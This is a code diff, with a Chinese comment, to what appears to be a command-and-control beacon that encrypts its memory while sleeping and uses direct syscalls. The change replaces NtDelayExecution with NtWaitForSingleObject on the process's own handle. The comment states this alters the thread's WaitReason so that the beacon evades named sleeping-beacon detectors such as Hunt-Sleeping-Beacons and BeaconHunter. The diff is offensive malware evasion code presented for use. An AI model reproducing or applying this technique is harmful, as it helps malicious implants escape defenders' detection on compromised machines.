@@ -71,13 +71,23 @@ static void SleepDecrypt()
 	}
 }
 
-void mySleep(ULONG ms) 
+/* 睡眠实现：用 NtWaitForSingleObject(NtCurrentProcess) 代替 NtDelayExecution。
+   两者都睡同样的时间，但线程的 WaitReason 不同：
+     NtDelayExecution            -> DelayExecution（"静止信标"检测的经典特征）
+     NtWaitForSingleObject(self) -> UserRequest（与普通程序等待事件一致）
+   社区里 Hunt-Sleeping-Beacons / BeaconHunter 一类检测就是盯 WaitReason 的。
+   编译加 -DNO_WAITREASON_MASK 可退回 NtDelayExecution。 */
+void mySleep(ULONG ms)
 {
 	if (ms == 0) return;
 	SleepEncrypt();
 	LARGE_INTEGER delay;
 	delay.QuadPart = -(LONGLONG)(ms * 10000);
+#ifndef NO_WAITREASON_MASK
+	NtWaitForSingleObject_SYSCALL(NtCurrentProcess(), FALSE, &delay);
+#else
 	NtDelayExecution_SYSCALL(FALSE, &delay);
+#endif
 	SleepDecrypt();
 }
 
